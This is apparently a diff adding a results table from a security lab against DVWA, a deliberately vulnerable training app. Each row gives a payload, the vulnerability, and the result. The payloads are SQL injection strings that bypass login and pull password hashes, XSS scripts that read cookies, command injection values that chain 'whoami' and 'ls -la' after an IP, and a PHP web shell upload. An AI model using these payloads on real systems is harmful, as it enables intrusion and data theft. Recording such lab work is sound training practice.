@@ -1,0 +1,12 @@
++-------------------------------------------------------+---------------------------+------------+---------------------------------------------------------------------------------+
+| Payload                                               | Vulnerability             | DVWA Level | Result                                                                          |
++-------------------------------------------------------+---------------------------+------------+---------------------------------------------------------------------------------+
+| 1' OR '1'='1                                          | SQL Injection             | Low        | Bypassed authentication (if used in login) / Returned all data                  |
+| 1' UNION SELECT user, password FROM users #           | SQL Injection             | Low        | Extracted usernames and password hashes successfully                            |
+| <script>alert('XSS')</script>                         | Reflected XSS             | Low        | JavaScript popup (alert) executed in the browser                                |
+| <script>alert(document.cookie)</script>               | Stored XSS                | Low        | Malicious script saved in database and executed on every page load              |
+| 8.8.8.8 && whoami                                     | Command Injection         | Low        | Executed system command and revealed web server user                            |
+| 127.0.0.1; ls -la                                     | Command Injection         | Low        | Executed system command to list server directory contents                       |
+| shell.php                                             | Unrestricted File Upload  | Low        | Successfully uploaded a PHP web shell to the server                             |
+| 12345678                                              | Brute Force               | Low        | Found valid admin password using Burp Suite Intruder                            |
++-------------------------------------------------------+---------------------------+------------+---------------------------------------------------------------------------------+
